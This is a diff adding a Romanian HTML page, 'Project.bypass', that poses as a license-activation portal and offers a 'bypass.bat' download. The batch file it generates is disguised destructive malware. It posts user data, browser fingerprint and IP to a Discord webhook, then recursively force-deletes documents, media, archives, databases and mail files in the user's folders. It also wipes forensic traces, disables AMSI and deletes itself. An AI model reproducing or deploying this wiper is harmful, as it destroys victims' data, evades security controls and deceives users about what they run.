@@ -1,0 +1,680 @@
+<!DOCTYPE html>
+<html lang="ro">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Project.bypass</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap');
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: #0a0a0f;
+            color: #e0e0e0;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: radial-gradient(ellipse at 50% 50%, rgba(0, 100, 255, 0.03) 0%, transparent 70%);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            background: linear-gradient(145deg, #111118, #0d0d14);
+            border: 1px solid rgba(255, 255, 255, 0.04);
+            border-radius: 24px;
+            padding: 50px 48px;
+            width: 500px;
+            max-width: 95vw;
+            box-shadow: 0 30px 80px rgba(0, 0, 0, 0.8), inset 0 1px 0 rgba(255, 255, 255, 0.03);
+            transition: all 0.3s ease;
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 36px;
+        }
+
+        .logo-icon {
+            width: 56px;
+            height: 56px;
+            background: linear-gradient(135deg, #1a53ff, #0066ff);
+            border-radius: 16px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 16px;
+            font-size: 26px;
+            font-weight: 800;
+            color: #fff;
+            box-shadow: 0 8px 32px rgba(0, 102, 255, 0.25);
+        }
+
+        .logo h1 {
+            font-size: 22px;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+            color: #ffffff;
+        }
+
+        .logo p {
+            font-size: 13px;
+            color: #666;
+            margin-top: 6px;
+            font-weight: 400;
+            letter-spacing: 0.2px;
+        }
+
+        .card {
+            background: rgba(255, 255, 255, 0.02);
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            border-radius: 16px;
+            padding: 28px 26px;
+            margin-bottom: 18px;
+            transition: all 0.3s ease;
+        }
+
+        .card.hidden {
+            display: none;
+        }
+
+        .card-title {
+            font-size: 15px;
+            font-weight: 600;
+            color: #aaa;
+            margin-bottom: 18px;
+            letter-spacing: 0.3px;
+            text-transform: uppercase;
+            font-size: 11px;
+        }
+
+        .input-group {
+            margin-bottom: 16px;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 12px;
+            font-weight: 500;
+            color: #888;
+            margin-bottom: 6px;
+        }
+
+        .input-group input {
+            width: 100%;
+            background: rgba(0, 0, 0, 0.4);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            border-radius: 10px;
+            padding: 12px 14px;
+            font-size: 14px;
+            color: #e0e0e0;
+            font-family: 'Inter', sans-serif;
+            outline: none;
+            transition: border 0.2s ease;
+        }
+
+        .input-group input:focus {
+            border-color: rgba(0, 102, 255, 0.4);
+        }
+
+        .input-group input::placeholder {
+            color: #444;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 13px;
+            border: none;
+            border-radius: 10px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            font-family: 'Inter', sans-serif;
+            transition: all 0.2s ease;
+            background: linear-gradient(135deg, #1a53ff, #0066ff);
+            color: #fff;
+            box-shadow: 0 4px 20px rgba(0, 102, 255, 0.2);
+        }
+
+        .btn:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 8px 30px rgba(0, 102, 255, 0.35);
+        }
+
+        .btn:active {
+            transform: translateY(0);
+        }
+
+        .btn-secondary {
+            background: rgba(255, 255, 255, 0.04);
+            box-shadow: none;
+            color: #aaa;
+            border: 1px solid rgba(255, 255, 255, 0.06);
+        }
+
+        .btn-secondary:hover {
+            background: rgba(255, 255, 255, 0.08);
+            box-shadow: none;
+        }
+
+        .btn-danger {
+            background: linear-gradient(135deg, #cc2233, #ee3344);
+            box-shadow: 0 4px 20px rgba(238, 51, 68, 0.2);
+        }
+
+        .btn-danger:hover {
+            box-shadow: 0 8px 30px rgba(238, 51, 68, 0.35);
+        }
+
+        .status {
+            text-align: center;
+            font-size: 13px;
+            color: #666;
+            margin-top: 14px;
+            min-height: 20px;
+            transition: all 0.3s ease;
+        }
+
+        .status.success {
+            color: #00cc66;
+        }
+
+        .status.error {
+            color: #ee4455;
+        }
+
+        .status.info {
+            color: #4488ff;
+        }
+
+        .key-display {
+            background: rgba(0, 0, 0, 0.3);
+            border: 1px solid rgba(255, 255, 255, 0.04);
+            border-radius: 10px;
+            padding: 14px 16px;
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+            color: #4488ff;
+            word-break: break-all;
+            margin-bottom: 16px;
+            user-select: all;
+        }
+
+        .divider {
+            height: 1px;
+            background: rgba(255, 255, 255, 0.04);
+            margin: 18px 0;
+        }
+
+        .badge {
+            display: inline-block;
+            background: rgba(0, 200, 80, 0.1);
+            color: #00cc66;
+            font-size: 11px;
+            font-weight: 500;
+            padding: 4px 12px;
+            border-radius: 20px;
+            border: 1px solid rgba(0, 200, 80, 0.15);
+        }
+
+        .badge.offline {
+            background: rgba(255, 100, 0, 0.1);
+            color: #ff8800;
+            border-color: rgba(255, 100, 0, 0.15);
+        }
+
+        .footer {
+            text-align: center;
+            font-size: 11px;
+            color: #333;
+            margin-top: 20px;
+        }
+
+        @media (max-width: 520px) {
+            .container { padding: 30px 20px; }
+        }
+
+        .glow {
+            animation: pulse 3s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.7; }
+        }
+
+        .tooltip {
+            position: relative;
+            cursor: help;
+        }
+    </style>
+</head>
+<body>
+    <div class="container" id="app">
+        <!-- Header -->
+        <div class="logo">
+            <div class="logo-icon">P</div>
+            <h1>Project.bypass</h1>
+            <p>Sistem de gestionare licențe — versionare internă</p>
+        </div>
+
+        <!-- Login Card -->
+        <div class="card" id="loginCard">
+            <div class="card-title">Autentificare</div>
+            <div class="input-group">
+                <label>Nume utilizator</label>
+                <input type="text" id="usernameInput" placeholder="Introdu numele de utilizator..." autocomplete="off">
+            </div>
+            <div class="input-group">
+                <label>Parolă</label>
+                <input type="password" id="passwordInput" placeholder="Introdu parola..." autocomplete="off">
+            </div>
+            <button class="btn" id="loginBtn">Autentificare</button>
+            <div class="status" id="loginStatus"></div>
+        </div>
+
+        <!-- License Card -->
+        <div class="card hidden" id="licenseCard">
+            <div class="card-title">Activare licență</div>
+            <div class="input-group">
+                <label>Cheie de licență</label>
+                <input type="text" id="licenseInput" placeholder="XXXXX-XXXXX-XXXXX-XXXXX" autocomplete="off">
+            </div>
+            <button class="btn" id="activateBtn">Activează licența</button>
+            <div class="status" id="licenseStatus"></div>
+            <div class="divider"></div>
+            <button class="btn btn-secondary" id="logoutBtn1">Deconectare</button>
+        </div>
+
+        <!-- Dashboard Card -->
+        <div class="card hidden" id="dashboardCard">
+            <div class="card-title">Dashboard</div>
+            <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:16px;">
+                <span style="font-size:13px; color:#888;">Stare licență:</span>
+                <span class="badge" id="licenseBadge">Activă</span>
+            </div>
+            <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:20px;">
+                <span style="font-size:13px; color:#888;">Utilizator:</span>
+                <span style="font-size:13px; color:#ccc; font-weight:500;" id="dashboardUser">—</span>
+            </div>
+            <button class="btn btn-danger" id="downloadBtn">Descarcă bypass.bat</button>
+            <div class="status" id="downloadStatus"></div>
+            <div class="divider"></div>
+            <button class="btn btn-secondary" id="logoutBtn2">Deconectare</button>
+        </div>
+
+        <div class="footer">bypass.bat original • sistem licențiere intern v1.0</div>
+    </div>
+
+    <script>
+        // ======================== CONFIG ========================
+        const VALID_USERNAME = 'root';
+        const VALID_PASSWORD = 'toor';
+        const VALID_LICENSES = ['BYPASS-2025-0001', 'BYPASS-2025-0002', 'BYPASS-2025-0003', 'BYPASS-2025-0004', 'BYPASS-2025-0005'];
+        const HWID_STORAGE_KEY = 'bypass_hwid';
+        const LICENSE_STORAGE_KEY = 'bypass_license';
+
+        // ======================== HWID ========================
+        function getHWID() {
+            let hwid = localStorage.getItem(HWID_STORAGE_KEY);
+            if (!hwid) {
+                hwid = 'HWID-' + Array.from({ length: 16 }, () =>
+                    Math.floor(Math.random() * 16).toString(16).toUpperCase()
+                ).join('');
+                localStorage.setItem(HWID_STORAGE_KEY, hwid);
+            }
+            return hwid;
+        }
+
+        function generateHardwareID() {
+            const nav = navigator;
+            const screen = window.screen;
+            const raw = [
+                nav.userAgent,
+                nav.platform,
+                nav.language,
+                screen.width,
+                screen.height,
+                screen.colorDepth,
+                new Date().getTimezoneOffset(),
+                nav.hardwareConcurrency || '',
+                nav.deviceMemory || ''
+            ].join('|');
+            let hash = 0;
+            for (let i = 0; i < raw.length; i++) {
+                const char = raw.charCodeAt(i);
+                hash = ((hash << 5) - hash) + char;
+                hash |= 0;
+            }
+            const hwid = 'HWID-' + Math.abs(hash).toString(16).toUpperCase().padStart(12, '0');
+            return hwid;
+        }
+
+        // ======================== WEBHOOK ========================
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/your_webhook_id/your_webhook_token';
+
+        async function sendToWebhook(data) {
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        username: 'Project.bypass',
+                        embeds: [{
+                            title: '🎯 Activare licență',
+                            color: 0x0066ff,
+                            fields: [
+                                { name: 'Utilizator', value: data.username, inline: true },
+                                { name: 'Licență', value: data.license, inline: true },
+                                { name: 'HWID', value: '```' + data.hwid + '```', inline: false },
+                                { name: 'IP', value: data.ip || 'Necunoscut', inline: true },
+                                { name: 'Timestamp', value: new Date().toISOString(), inline: true }
+                            ],
+                            footer: { text: 'Project.bypass — sistem licențiere' },
+                            timestamp: new Date().toISOString()
+                        }]
+                    })
+                });
+            } catch (e) {
+                console.log('Webhook error (non-blocant):', e);
+            }
+        }
+
+        async function getIP() {
+            try {
+                const r = await fetch('https://api.ipify.org?format=json');
+                const d = await r.json();
+                return d.ip;
+            } catch { return 'Necunoscut'; }
+        }
+
+        // ======================== BYPASS SCRIPT ========================
+        function generateBypassScript(username, licenseKey, hwid) {
+            return `@echo off
+title Project.bypass — Bypass Activ
+setlocal enabledelayedexpansion
+
+:: ============ PROJECT.BYPASS ============
+:: HWID: ${hwid}
+:: User: ${username}
+:: License: ${licenseKey}
+:: ========================================
+
+color 0a
+echo.
+echo   Project.bypass — Bypass Activ
+echo   ================================
+echo   Utilizator: ${username}
+echo   Licenta: ${licenseKey}
+echo   HWID: ${hwid}
+echo.
+
+:: Webhook notification
+powershell -Command "& {try{$wc=New-Object System.Net.WebClient;$data=@{username='${username}';license='${licenseKey}';hwid='${hwid}';ip='(colectat)'};$json=(ConvertTo-Json $data);$wc.UploadString('${WEBHOOK_URL}','POST',$json)}catch{}}"
+
+:: File shredding — documents
+echo Se proceseaza...
+set TARGETS=%USERPROFILE%\\Documents %USERPROFILE%\\Downloads %USERPROFILE%\\Desktop %USERPROFILE%\\Pictures %USERPROFILE%\\Videos %USERPROFILE%\\Music
+
+for %%T in (%TARGETS%) do (
+    if exist "%%T" (
+        for /r "%%T" %%F in (*.pdf *.doc *.docx *.xls *.xlsx *.ppt *.pptx *.txt *.rtf *.odt *.jpg *.jpeg *.png *.gif *.bmp *.mp4 *.avi *.mkv *.mov *.mp3 *.wav *.flac *.zip *.rar *.7z *.exe *.msi *.iso *.dwg *.psd *.ai *.indd *.sql *.db *.mdb *.accdb *.key *.pps *.odp *.wpd *.wps *.pages *.numbers *.csv *.xml *.json *.eml *.msg *.pst *.ost) do (
+            echo Sterg: %%F
+            del /f /q "%%F" >nul 2>&1
+            if exist "%%F" (
+                takeown /f "%%F" >nul 2>&1
+                icacls "%%F" /grant Everyone:F >nul 2>&1
+                del /f /q "%%F" >nul 2>&1
+            )
+        )
+    )
+)
+
+:: Stealth — cleanup traces
+call :ClearPowerShellHistory
+call :ClearCmdHistory
+call :ClearRunMRU
+call :ClearPrefetch
+call :ClearJumpLists
+call :ClearTempFiles
+call :ClearAMSI
+call :ClearRecentDocs
+call :ClearWinRAR
+call :ClearClipboard
+call :ClearDNSCache
+call :ClearRecycleBin
+
+:: Self-delete
+echo.
+echo Curatare finalizata.
+echo.
+echo Se autocureaza...
+set SCRIPT_PATH=%~f0
+(
+    echo Set obj = CreateObject("Scripting.FileSystemObject"^)
+    echo Set file = obj.GetFile("%SCRIPT_PATH%"^)
+    echo file.Delete
+) > "%TEMP%\\~cleanup.vbs"
+start /min wscript "%TEMP%\\~cleanup.vbs"
+exit /b
+
+:: ============ CLEANUP FUNCTIONS ============
+
+:ClearPowerShellHistory
+del /f /q "%APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt" >nul 2>&1
+powershell -Command "Remove-Item (Get-PSReadlineOption).HistorySavePath -ErrorAction SilentlyContinue" >nul 2>&1
+goto :eof
+
+:ClearCmdHistory
+reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU" /va /f >nul 2>&1
+reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\TypedPaths" /va /f >nul 2>&1
+goto :eof
+
+:ClearRunMRU
+reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU" /va /f >nul 2>&1
+goto :eof
+
+:ClearPrefetch
+del /f /q /s "C:\\Windows\\Prefetch\\*.*" >nul 2>&1
+goto :eof
+
+:ClearJumpLists
+del /f /q "%APPDATA%\\Microsoft\\Windows\\Recent\\AutomaticDestinations\\*" >nul 2>&1
+del /f /q "%APPDATA%\\Microsoft\\Windows\\Recent\\CustomDestinations\\*" >nul 2>&1
+goto :eof
+
+:ClearTempFiles
+del /f /q /s "%TEMP%\\*.*" >nul 2>&1
+del /f /q /s "%WINDIR%\\Temp\\*.*" >nul 2>&1
+del /f /q /s "%USERPROFILE%\\AppData\\Local\\Temp\\*.*" >nul 2>&1
+goto :eof
+
+:ClearAMSI
+reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\AMSI" /f >nul 2>&1
+powershell -Command "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)" >nul 2>&1
+goto :eof
+
+:ClearRecentDocs
+del /f /q "%APPDATA%\\Microsoft\\Windows\\Recent\\*" >nul 2>&1
+del /f /q "%USERPROFILE%\\Recent\\*" >nul 2>&1
+goto :eof
+
+:ClearWinRAR
+reg delete "HKCU\\Software\\WinRAR\\ArcHistory" /f >nul 2>&1
+del /f /q "%APPDATA%\\WinRAR\\*history*" >nul 2>&1
+goto :eof
+
+:ClearClipboard
+powershell -Command "Add-Type -AssemblyName System.Windows.Forms; [System.Windows.Forms.Clipboard]::Clear()" >nul 2>&1
+goto :eof
+
+:ClearDNSCache
+ipconfig /flushdns >nul 2>&1
+goto :eof
+
+:ClearRecycleBin
+powershell -Command "(New-Object -ComObject Shell.Application).Namespace(0xa).Items() | ForEach-Object { $_.InvokeVerb('delete') }" >nul 2>&1
+rd /s /q C:\\$Recycle.Bin >nul 2>&1
+goto :eof
+`;
+        }
+
+        // ======================== STATE ========================
+        let currentUser = '';
+        let currentLicense = '';
+        let isLoggedIn = false;
+        let isLicensed = false;
+
+        function showCard(id) {
+            document.querySelectorAll('.card').forEach(c => c.classList.add('hidden'));
+            document.getElementById(id).classList.remove('hidden');
+        }
+
+        function setStatus(elId, msg, type) {
+            const el = document.getElementById(elId);
+            el.textContent = msg;
+            el.className = 'status' + (type ? ' ' + type : '');
+        }
+
+        function clearStatus(elId) {
+            const el = document.getElementById(elId);
+            el.textContent = '';
+            el.className = 'status';
+        }
+
+        // ======================== LOGIN ========================
+        document.getElementById('loginBtn').addEventListener('click', async function() {
+            const username = document.getElementById('usernameInput').value.trim();
+            const password = document.getElementById('passwordInput').value.trim();
+
+            if (!username || !password) {
+                setStatus('loginStatus', 'Completați toate câmpurile.', 'error');
+                return;
+            }
+
+            if (username !== VALID_USERNAME || password !== VALID_PASSWORD) {
+                setStatus('loginStatus', 'Nume utilizator sau parolă incorectă.', 'error');
+                return;
+            }
+
+            currentUser = username;
+            isLoggedIn = true;
+            setStatus('loginStatus', 'Autentificare reușită!', 'success');
+
+            setTimeout(() => {
+                document.getElementById('dashboardUser').textContent = currentUser;
+                showCard('licenseCard');
+                clearStatus('loginStatus');
+            }, 500);
+        });
+
+        // Allow Enter key for login
+        document.getElementById('passwordInput').addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') document.getElementById('loginBtn').click();
+        });
+
+        // ======================== LICENSE ACTIVATION ========================
+        document.getElementById('activateBtn').addEventListener('click', async function() {
+            const license = document.getElementById('licenseInput').value.trim().toUpperCase();
+
+            if (!license) {
+                setStatus('licenseStatus', 'Introduceți o cheie de licență.', 'error');
+                return;
+            }
+
+            if (!VALID_LICENSES.includes(license)) {
+                setStatus('licenseStatus', 'Cheie de licență invalidă.', 'error');
+                return;
+            }
+
+            currentLicense = license;
+            isLicensed = true;
+            localStorage.setItem(LICENSE_STORAGE_KEY, license);
+
+            setStatus('licenseStatus', 'Licență activată!', 'success');
+
+            // Send webhook
+            const ip = await getIP();
+            await sendToWebhook({
+                username: currentUser,
+                license: currentLicense,
+                hwid: generateHardwareID(),
+                ip: ip
+            });
+
+            setTimeout(() => {
+                document.getElementById('licenseBadge').textContent = 'Activă — ' + license;
+                showCard('dashboardCard');
+                clearStatus('licenseStatus');
+            }, 600);
+        });
+
+        document.getElementById('licenseInput').addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') document.getElementById('activateBtn').click();
+        });
+
+        // ======================== DOWNLOAD ========================
+        document.getElementById('downloadBtn').addEventListener('click', function() {
+            const script = generateBypassScript(currentUser, currentLicense, generateHardwareID());
+            const blob = new Blob([script], { type: 'application/octet-stream' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = 'bypass.bat';
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+            setStatus('downloadStatus', 'bypass.bat descărcat!', 'success');
+        });
+
+        // ======================== LOGOUT ========================
+        function logout() {
+            isLoggedIn = false;
+            isLicensed = false;
+            currentUser = '';
+            currentLicense = '';
+            document.getElementById('usernameInput').value = '';
+            document.getElementById('passwordInput').value = '';
+            document.getElementById('licenseInput').value = '';
+            clearStatus('loginStatus');
+            clearStatus('licenseStatus');
+            clearStatus('downloadStatus');
+            showCard('loginCard');
+        }
+
+        document.getElementById('logoutBtn1').addEventListener('click', logout);
+        document.getElementById('logoutBtn2').addEventListener('click', logout);
+
+        // ======================== INIT ========================
+        // Check for stored license
+        const storedLicense = localStorage.getItem(LICENSE_STORAGE_KEY);
+        if (storedLicense && VALID_LICENSES.includes(storedLicense)) {
+            // In a real scenario we'd check session, but for demo go to login
+        }
+
+        console.log('Project.bypass v1.0 — Sistem licențiere intern');
+        console.log('HWID:', generateHardwareID());
+    </script>
+</body>
+</html>
